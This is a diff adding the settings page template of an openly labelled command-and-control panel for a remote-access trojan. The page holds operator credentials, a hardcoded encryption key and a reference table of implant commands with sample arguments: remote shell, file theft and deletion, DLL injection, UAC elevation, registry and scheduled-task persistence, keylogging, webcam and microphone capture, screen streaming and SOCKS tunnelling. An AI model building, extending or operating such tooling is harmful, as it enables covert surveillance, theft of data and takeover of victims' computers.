@@ -1,0 +1,43 @@
+{% extends "base.html" %}{% block title %}Settings{% endblock %}
+{% block body %}
+<div class="page-header"><h1 class="page-title">Settings</h1>
+  <p class="page-description">Endpoint y credenciales</p></div>
+<div class="card">
+  <div class="card-header"><span class="card-title">C2</span></div>
+  <div class="form-group"><label class="form-label">API host</label>
+    <input class="form-input" value="{{ request.url_root }}" readonly></div>
+  <div class="form-group"><label class="form-label">Ultima build key</label>
+    <input class="form-input text-mono" value="{{ build.api_key if build else 'sin builds' }}" readonly></div>
+  <div class="form-group"><label class="form-label">Fernet key</label>
+    <input class="form-input text-mono" value="dK9mT3nR7xQ2pL8wF4jH6yB1cN5gA0sZ12345678abc=" readonly></div>
+</div>
+<div class="card">
+  <div class="card-header"><span class="card-title">Cuenta</span></div>
+  <p class="text-muted">Unico usuario: <span class="text-mono">zDrowzy</span>. Cambiar password:</p>
+  <div class="code-block mt-1"><div class="code-content"><pre>python app.py --set-password "nueva-clave"</pre></div></div>
+</div>
+<div class="card">
+  <div class="card-header"><span class="card-title">Comandos remotos</span></div>
+  <div class="kv">
+    <dt>shell</dt><dd>{"line":"whoami"}</dd>
+    <dt>ls</dt><dd>{"path":"C:\\"}</dd>
+    <dt>ls_json</dt><dd>{"path":"C:\\Users"}</dd>
+    <dt>read_chunk</dt><dd>{"path":"C:\\x","offset":0,"len":524288}</dd>
+    <dt>write_chunk</dt><dd>{"path":"C:\\x","offset":0,"b64":"..."}</dd>
+    <dt>del</dt><dd>{"path":"C:\\x"}</dd>
+    <dt>rename</dt><dd>{"path":"C:\\a","to":"C:\\b"}</dd>
+    <dt>inject</dt><dd>{"pid":1234,"dll":"C:\\x.dll"}</dd>
+    <dt>uac</dt><dd>{"cmd":"cmd.exe"}</dd>
+    <dt>ps / kill_pid</dt><dd>- / {"pid":1234}</dd>
+    <dt>svc_list / svc_start</dt><dd>- / {"name":"Spooler"}</dd>
+    <dt>reg_read / reg_write</dt><dd>{"hive":"HKCU","subkey":"Software\\X"}</dd>
+    <dt>task_list / task_add</dt><dd>- / {"name":"x","cmd":"y"}</dd>
+    <dt>pty_open / pty_in</dt><dd>- / {"data":"dir"}</dd>
+    <dt>stream_start / stream_stop</dt><dd>{"fps":2,"w":960} / -</dd>
+    <dt>keylog_start / keylog_stop</dt><dd>- / -</dd>
+    <dt>webcam / mic</dt><dd>- / {"secs":5}</dd>
+    <dt>socks_start / forward</dt><dd>{"port":1080} / {"lport":8080,"rhost":"127.0.0.1","rport":80}</dd>
+    <dt>kill</dt><dd>-</dd>
+  </div>
+</div>
+{% endblock %}
